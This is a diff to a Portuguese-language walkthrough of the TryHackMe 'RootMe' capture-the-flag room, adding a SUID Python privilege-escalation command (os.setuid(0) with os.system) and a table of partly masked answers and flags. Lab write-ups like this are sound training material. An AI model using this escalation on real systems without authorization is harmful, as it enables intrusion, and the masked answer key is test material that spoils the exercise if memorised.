@@ -15,5 +15,31 @@ Sala: [RootMe](https://tryhackme.com/room/rrootme) · Categoria: Challenge
 ## Escalada
 
 5. Procure binários SUID com `find / -type f -perm -4000 2>/dev/null`. Inspecione os caminhos de Python encontrados com `ls -l` para identificar o interpretador pertencente a root com bit SUID.
-6. Use o interpretador para ajustar o UID efetivo e executar um comando privilegiado. Exemplo: `/usr/bin/python2.7 -c 'import os; os.setuid(0); os.system("id")'`. Confirme `uid=0` e leia `/root/root.txt`.
+6. Use o interpretador SUID encontrado para ajustar o UID efetivo e executar um comando privilegiado. Substitua o valor de `PY_SUID` pelo caminho observado em `ls -l`:
+
+```bash
+PY_SUID='<CAMINHO_DO_PYTHON_SUID>'
+"$PY_SUID" -c 'import os; os.setuid(0); os.system("id")'
+```
+
+Confirme `uid=0` e leia `/root/root.txt`.
 7. Encerre a Lab Machine e remova os arquivos de teste da Kali. O próprio encerramento da VM descarta o upload no alvo.
+
+## Perguntas e respostas mascaradas
+
+| Tarefa | # | Pergunta | Resposta mascarada |
+| --- | --- | --- | --- |
+| 1 | 1 | Task 1 Q1 | Sem resposta; clique em **Check** |
+| 2 | 1 | portas abertas | `...` |
+| 2 | 2 | versão do Apache | `2.4...` |
+| 2 | 3 | serviço de acesso remoto | `s...` |
+| 2 | 4 | Task 2 Q4 | Sem resposta; clique em **Check** |
+| 2 | 5 | diretório de upload | `/pa...` |
+| 3 | 1 | flag do usuário | `THM{y0u...}` |
+| 4 | 1 | binário SUID | `/us...` |
+| 4 | 2 | Task 4 Q2 | Sem resposta; clique em **Check** |
+| 4 | 3 | flag de root | `THM{pr1...}` |
+
+## Arquivos auxiliares
+
+Este guia não requer arquivos auxiliares; os comandos estão no próprio texto.
